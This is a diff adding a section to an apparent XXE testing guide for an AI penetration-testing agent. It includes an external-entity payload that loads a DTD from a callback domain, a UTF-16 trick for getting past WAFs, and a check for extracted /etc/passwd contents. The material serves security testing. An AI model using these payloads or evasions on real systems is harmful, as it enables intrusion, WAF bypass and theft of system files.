@@ -175,6 +175,40 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 - OOXML (docx/xlsx/pptx) are ZIPs containing XML
 - Insert payloads into document.xml, rels, or drawing XML and repackage
 
+## Autonomous Metis Tool Orchestration for XXE
+
+Testing XXE in hardened enterprise environments requires handling WAF inspection, blind out-of-band channels, and alternative document formats.
+
+### 1. Built-in OAST Listener Configuration
+Never attempt to execute external network CLI tools when testing blind XXE:
+- Call `configure_callback_endpoint(protocol="http")` or `configure_callback_endpoint(protocol="dns")` to register a correlated callback URI.
+- Insert the generated domain or URL into the external entity definition:
+  ```xml
+  <!DOCTYPE test [ <!ENTITY % dtd SYSTEM "http://YOUR_CALLBACK_DOMAIN/eval.dtd"> %dtd; ]>
+  ```
+- Send the XML payload via Caido `repeat_request`.
+- Verify out-of-band interaction using `check_callback_hits(token=callback_token)`.
+
+### 2. Autonomous WAF Evasion & XML Encoding Manipulation
+Enterprise WAFs (AWS WAF, Cloudflare) scan for the literal string `<!DOCTYPE` or `SYSTEM` in UTF-8:
+- **Charset Transmutation**: Invoke `repeat_request` with UTF-16 encoding:
+  ```json
+  repeat_request(
+    request_id=xml_req_id,
+    modifications={
+      "headers": {"Content-Type": "application/xml; charset=utf-16"},
+      "charset": "utf-16"
+    }
+  )
+  ```
+  Most XML parsers automatically decode UTF-16, UTF-16BE, or EBCDIC based on byte order marks (BOM), while edge WAFs failing to decode the multi-byte stream pass the payload uninspected.
+- Call `generate_waf_evasion_variants(payload=raw_xml, vulnerability_type="xxe")` to test parameter entity indirection and parameter wrappers.
+
+### 3. Deterministic File Extraction Verification
+- When extracting local system files via reflected XML endpoints:
+  - Invoke `verify_canary_or_math(response_body=resp_text, expected_file_signature="etc_passwd")`.
+  - The tool deterministically checks for root account definitions (`root:x:0:0:`), providing indisputable evidence in the final report.
+
 ## Testing Methodology
 
 1. **Inventory consumers** - Endpoints, upload parsers, background jobs, CLI tools, converters, third-party SDKs
